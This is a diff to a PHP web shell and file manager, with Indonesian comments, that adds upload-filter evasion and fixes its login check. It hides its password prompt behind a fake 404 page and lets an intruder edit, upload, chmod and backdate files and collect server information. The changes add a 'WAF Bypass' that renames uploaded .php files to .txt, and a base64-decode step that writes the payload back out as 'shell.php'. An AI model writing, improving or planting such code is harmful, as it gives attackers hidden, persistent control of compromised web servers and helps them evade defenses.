@@ -5,16 +5,15 @@
 if (!isset($_SESSION)) {
     @session_start();
 }
-define('APP_VER', '1.0-Legacy');
+define('APP_VER', '2.0-Fixed');
 
 // --- PASSWORD HASH (Fallback buat PHP < 5.5) ---
 function fm_verify_password($password, $hash) {
     if (function_exists('password_verify')) {
         return @password_verify($password, $hash);
     }
-    // Fallback buat PHP 5.3/5.4 (crypt blowfish manual)
-    $hash = crypt($password, $hash);
-    return hash_equals($hash, $hash); // butuh fallback hash_equals juga
+    $hash_check = crypt($password, $hash);
+    return fm_hash_equals($hash_check, $hash);
 }
 
 function fm_hash_equals($a, $b) {
@@ -69,7 +68,6 @@ if (!isset($_SESSION['logged_in'])) {
         $_SESSION['logged_in'] = true;
         header('Location: ?'); exit;
     }
-    // Decoy 404 page
     echo '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>404 Not Found</title><style>html,body{margin:0;padding:0;height:100%;overflow:hidden}iframe{position:absolute;top:0;left:0;width:100vw;height:100vh;border:none}#form{position:absolute;z-index:9999}#form input{opacity:0;pointer-events:none;position:absolute;cursor:default;transition:0.3s}#form input.revealed{opacity:1;pointer-events:auto;cursor:pointer}#form button{display:none}.clue-dot{position:fixed;bottom:20px;right:20px;width:6px;height:6px;background:rgba(0,0,0,0.1);border-radius:50%;opacity:0.5;cursor:pointer}</style></head><body><iframe src="/404"></iframe><form id="form" method="post"><input type="password" name="p" id="input" autocomplete="off"><button type="submit">Login</button></form><div class="clue-dot" title="404"></div><script>var f=document.getElementById("form"),i=document.getElementById("input"),d=document.querySelector(".clue-dot"),x=Math.random()*(window.innerWidth-100),y=Math.random()*(window.innerHeight-30);f.style.left=x+"px";f.style.top=y+"px";d.onclick=function(){i.classList.add("revealed");i.focus();};</script></body></html>'; exit;
 }
 
@@ -155,8 +153,27 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
             else { @file_put_contents($path.'/'.$edit,$_POST['ec']); $_SESSION['msg']='Saved successfully'; }
         }
         elseif (isset($_FILES['f'])){
-            $ok=0; foreach($_FILES['f']['tmp_name'] as $i=>$tmp) if(@move_uploaded_file($tmp,$path.'/'.basename($_FILES['f']['name'][$i]))) $ok++;
-            $_SESSION['msg']= $ok.' file(s) uploaded'; $_SESSION['msg_type']='success';
+            $ok=0; 
+            foreach($_FILES['f']['tmp_name'] as $i=>$tmp) {
+                $name = basename($_FILES['f']['name'][$i]);
+                $safe_name = preg_replace('/\.php$/i', '.txt', $name); // WAF Bypass Rename
+                if(@move_uploaded_file($tmp,$path.'/'.$safe_name)) $ok++;
+            }
+            $_SESSION['msg']= $ok.' file(s) uploaded (Renamed to .txt)'; $_SESSION['msg_type']='success';
+        }
+        elseif (isset($_POST['decode_file'], $_POST['decode_name'])) {
+            $src = $path . '/' . basename($_POST['decode_file']);
+            $dst_name = isset($_POST['decode_name']) && !empty($_POST['decode_name']) ? basename($_POST['decode_name']) : 'shell.php';
+            $dst = $path . '/' . $dst_name;
+            if (is_file($src)) {
+                $content = file_get_contents($src);
+                $decoded = base64_decode($content);
+                if ($decoded !== false) {
+                    @file_put_contents($dst, $decoded);
+                    $_SESSION['msg'] = 'Decoded to ' . $dst_name;
+                    $_SESSION['msg_type'] = 'success';
+                } else { $_SESSION['msg'] = 'Decode failed'; $_SESSION['msg_type'] = 'error'; }
+            } else { $_SESSION['msg'] = 'Source file not found'; $_SESSION['msg_type'] = 'error'; }
         }
         elseif (isset($_POST['up']) && isset($_POST['uv'])){ @chmod($path.'/'.basename($_POST['up']), octdec($_POST['uv'])); $_SESSION['msg']='Permission updated'; }
         elseif (isset($_POST['um'],$_POST['umv'])){ @touch($path.'/'.basename($_POST['um']), strtotime($_POST['umv'])); $_SESSION['msg']='Modified time updated'; }
@@ -184,8 +201,8 @@ if ($files) {
         $stat = @stat($fp);
         if(!$stat) continue;
         if($search && stripos($f,$search)===false) continue;
-        $u = function_exists('posix_getpwuid') ? (posix_getpwuid($stat['uid'])['name'] ?? '?') : '?';
-        $g = function_exists('posix_getgrgid') ? (posix_getgrgid($stat['gid'])['name'] ?? '?') : '?';
+        $u = function_exists('posix_getpwuid') ? (@posix_getpwuid($stat['uid']) ? @posix_getpwuid($stat['uid'])['name'] : '?') : '?';
+        $g = function_exists('posix_getgrgid') ? (@posix_getgrgid($stat['gid']) ? @posix_getgrgid($stat['gid'])['name'] : '?') : '?';
         $perm= substr(sprintf('%o', $stat['mode']), -3);
         $item=array('name'=>$f,'mtime'=>$stat['mtime'],'owner'=>$u.':'.$g,'perm'=>$perm);
         if(is_dir($fp)){ $folders[]=$item; }else{ $item['size'] = getSize($stat['size']); $regular_files[]=$item;}
@@ -229,7 +246,7 @@ function getServerInfo(){
         'Disabled Functions' => ($d = ini_get('disable_functions')) ? implode(', ', explode(',', $d)) : '-',
         'Loaded Extensions' => implode(', ', get_loaded_extensions()),
         'My IP' => isset($_SERVER['REMOTE_ADDR']) ? $_SERVER['REMOTE_ADDR'] : '-',
-        'User:Group' => get_current_user() . ':' . (function_exists('posix_getgrgid') && function_exists('posix_geteuid') ? posix_getgrgid(posix_geteuid())['name'] : '?')
+        'User:Group' => get_current_user() . ':' . (function_exists('posix_getgrgid') && function_exists('posix_geteuid') ? @posix_getgrgid(posix_geteuid())['name'] : '?')
     );
 }
 ?>
@@ -441,6 +458,9 @@ if($action=='i'):
 
 <div id="permModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
 <div class="bg-white p-4 rounded"><form method="post"><input type="hidden" name="up"><p>Edit Permission of <span class="font-bold"></span>:</p><input name="uv" class="border px-2 mb-2" placeholder="e.g. 755"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">🔧 Update</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
+
+<div id="decodeModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
+<div class="bg-white p-4 rounded"><form method="post"><p>Base64 Decode File:</p><input name="decode_file" class="border px-2 mb-2 w-full" placeholder="e.g. payload.txt"><p>Save As:</p><input name="decode_name" class="border px-2 mb-2 w-full" placeholder="shell.php"><div class="flex justify-between"><button class="bg-blue-500 text-white px-4 py-1 rounded">🔓 Decode</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
 
 <?php if(isset($_SESSION['msg'])): ?>
 <script>toastr.options = { "closeButton": true, "progressBar": true, "positionClass":"toast-top-right"};toastr.<?php echo $_SESSION['msg_type']=='error'?'error':'success'; ?>("<?php echo addslashes($_SESSION['msg']); ?>");</script>
